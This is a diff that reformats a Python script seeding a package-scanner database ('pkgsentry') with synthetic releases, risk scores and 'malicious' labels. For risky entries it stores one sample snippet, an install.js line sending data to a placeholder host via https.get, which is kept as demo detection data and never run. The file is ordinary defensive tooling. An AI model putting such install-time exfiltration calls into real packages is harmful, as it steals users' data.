@@ -37,17 +37,56 @@ def main(n: int = 60) -> None:
             rid = c.execute(
                 """INSERT INTO releases (ecosystem, name, version, published_at, discovered_at, metadata, status)
                    VALUES (%s, %s, %s, %s, %s, %s, 'scored') RETURNING id""",
-                (eco, f"pkgsentry-demo-{i}", f"1.0.{i}", t - timedelta(seconds=40), t,
-                 Jsonb({"seed": True, "description": "synthetic demo release", "maintainers": ["demo"], "n_versions": 1})),
+                (
+                    eco,
+                    f"pkgsentry-demo-{i}",
+                    f"1.0.{i}",
+                    t - timedelta(seconds=40),
+                    t,
+                    Jsonb(
+                        {
+                            "seed": True,
+                            "description": "synthetic demo release",
+                            "maintainers": ["demo"],
+                            "n_versions": 1,
+                        }
+                    ),
+                ),
             ).fetchone()["id"]
-            reasons = [{"feature": f, "text": txt, "weight": round(rnd.uniform(0.1, 0.9), 3)} for f, txt in rnd.sample(REASONS, 3)] if risky else []
-            snippets = [{"file": "install.js", "line": 3, "category": "network", "install": True,
-                         "text": "https.get('https://example.invalid/collect?d=' + data)  // synthetic"}] if risky else []
-            c.execute("INSERT INTO scores (release_id, score, model_version, reasons, scored_at) VALUES (%s, %s, 'seed', %s, %s)",
-                      (rid, score, Jsonb(reasons), t + timedelta(seconds=25)))
-            c.execute("INSERT INTO features (release_id, features, snippets) VALUES (%s, %s, %s)", (rid, Jsonb({"seed": 1}), Jsonb(snippets)))
+            reasons = (
+                [
+                    {"feature": f, "text": txt, "weight": round(rnd.uniform(0.1, 0.9), 3)}
+                    for f, txt in rnd.sample(REASONS, 3)
+                ]
+                if risky
+                else []
+            )
+            snippets = (
+                [
+                    {
+                        "file": "install.js",
+                        "line": 3,
+                        "category": "network",
+                        "install": True,
+                        "text": "https.get('https://example.invalid/collect?d=' + data)  // synthetic",
+                    }
+                ]
+                if risky
+                else []
+            )
+            c.execute(
+                "INSERT INTO scores (release_id, score, model_version, reasons, scored_at) VALUES (%s, %s, 'seed', %s, %s)",
+                (rid, score, Jsonb(reasons), t + timedelta(seconds=25)),
+            )
+            c.execute(
+                "INSERT INTO features (release_id, features, snippets) VALUES (%s, %s, %s)",
+                (rid, Jsonb({"seed": 1}), Jsonb(snippets)),
+            )
             if risky and i % 2 == 0:
-                c.execute("INSERT INTO labels (release_id, label, reviewer, note) VALUES (%s, 'malicious', 'seed', 'synthetic')", (rid,))
+                c.execute(
+                    "INSERT INTO labels (release_id, label, reviewer, note) VALUES (%s, 'malicious', 'seed', 'synthetic')",
+                    (rid,),
+                )
     print(f"seeded {n} synthetic releases")
 
 
